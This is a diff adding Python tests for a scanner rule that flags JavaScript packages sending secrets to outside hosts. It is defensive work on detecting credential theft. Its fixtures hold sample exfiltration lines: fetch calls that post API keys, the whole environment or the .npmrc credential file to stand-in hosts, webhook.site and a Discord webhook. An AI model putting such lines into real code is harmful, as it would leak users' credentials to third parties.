@@ -112,3 +112,79 @@ def test_update_and_credential_file() -> None:
     npmrc = 'fetch(u, { body: fs.readFileSync(home + "/.npmrc") }); module.exports = 1;'
     (finding,) = RULE.evaluate_code(change({"package.json": "{}", "index.js": npmrc}))
     assert "a credential file" in finding.explanation
+
+
+# v2 (fix loop F3, K-7): a client's own key sent to its own service is not counted.
+
+
+def _sends(variable: str, url: str, body: bool = True) -> str:
+    if body:
+        call = (
+            f'fetch("{url}", {{ method: "POST", body: JSON.stringify({{ key: '
+            f"process.env.{variable} }}) }});"
+        )
+    else:
+        call = f"fetch(`{url}?key=${{process.env.{variable}}}`);"
+    return call + "\nmodule.exports = {};\n"
+
+
+def _fires(source: str) -> list[Severity]:
+    found = RULE.evaluate_code(change({"package.json": "{}", "index.js": source}))
+    return [f.severity for f in found]
+
+
+def test_own_vendor_keys_to_their_own_service_are_not_counted() -> None:
+    for variable, url, body in (
+        ("OPENAI_API_KEY", "https://api.openai.com/v1/responses", True),
+        ("FLYING_FREE_TOKEN", "https://api.flying-free.app/v1/sync", True),
+        ("PULSE_SECRET_KEY", "https://pulse.example/api", False),
+        ("GEMINI_API_KEY", "https://generativelanguage.googleapis.com/v1beta/models", False),
+        ("RAYBASE_ADMIN_COOKIE", "https://admin.raybase.co.uk/api", True),
+    ):
+        assert _fires(_sends(variable, url, body)) == [], variable
+
+
+def test_keys_sent_anywhere_else_still_fire() -> None:
+    for variable, url in (
+        ("OPENAI_API_KEY", "https://x.example.invalid/c"),  # a third party
+        ("OPENAI_API_KEY", "https://api.openai.com.example.invalid/c"),  # a look-alike
+        ("OPENAI_API_KEY", "https://openai-proxy.example.invalid/c"),
+        ("STRIPE_SECRET_KEY", "https://api.openai.com/v1"),  # another vendor's key
+        ("NPM_TOKEN", "https://registry.npmjs.org/-/whoami"),  # a worm's own vendor
+        ("GITHUB_TOKEN", "https://api.github.com/user/repos"),
+        ("AWS_SECRET_ACCESS_KEY", "https://bucket.s3.amazonaws.com/x"),  # anyone's bucket
+        ("VERCEL_TOKEN", "https://kx.vercel.app/c"),  # anyone's app
+        ("API_KEY", "https://api.openai.com/v1"),  # no vendor named
+    ):
+        assert _fires(_sends(variable, url)) == [Severity.MEDIUM], (variable, url)
+    # A webhook, an OAST host or an address stays HIGH, the vendor's name or not.
+    webhook = f"https://discord.com/api/webhooks/123456789012345678/{UUID}"
+    assert _fires(_sends("DISCORD_TOKEN", webhook)) == [Severity.HIGH]
+    assert _fires(_sends("OPENAI_API_KEY", f"https://webhook.site/{UUID}")) == [Severity.HIGH]
+
+
+def test_own_vendor_needs_one_variable_and_a_known_host() -> None:
+    whole = (
+        'fetch("https://api.openai.com/v1", { method: "POST", body: JSON.stringify(process.env) });'
+    )
+    assert _fires(whole + "\nmodule.exports = {};\n") == [Severity.MEDIUM]
+    unknown = "fetch(base + '/v1', { method: 'POST', body: process.env.OPENAI_API_KEY });"
+    assert _fires(unknown + "\nmodule.exports = {};\n") == [Severity.MEDIUM]
+    # one flow to its own vendor and one to a third party: the third party's is reported
+    both = _sends("OPENAI_API_KEY", "https://api.openai.com/v1").replace(
+        "module.exports = {};", ""
+    ) + _sends("ANTHROPIC_API_KEY", "https://x.example.invalid/c")
+    (finding,) = RULE.evaluate_code(change({"package.json": "{}", "index.js": both}))
+    assert "ANTHROPIC_API_KEY" in finding.explanation
+    assert "OPENAI_API_KEY" not in finding.explanation
+
+
+def test_own_vendor_reads_the_host_strictly() -> None:
+    from kitsunox.rules.load_exfil import _registrable
+
+    assert _registrable("api.openai.com") == "openai" and _registrable("x.co.uk") == "x"
+    assert _registrable("198.51.100.7") is None and _registrable("localhost") is None
+
+
+def test_version() -> None:
+    assert LoadExfil.version == 2  # fix loop F3: own-vendor keys
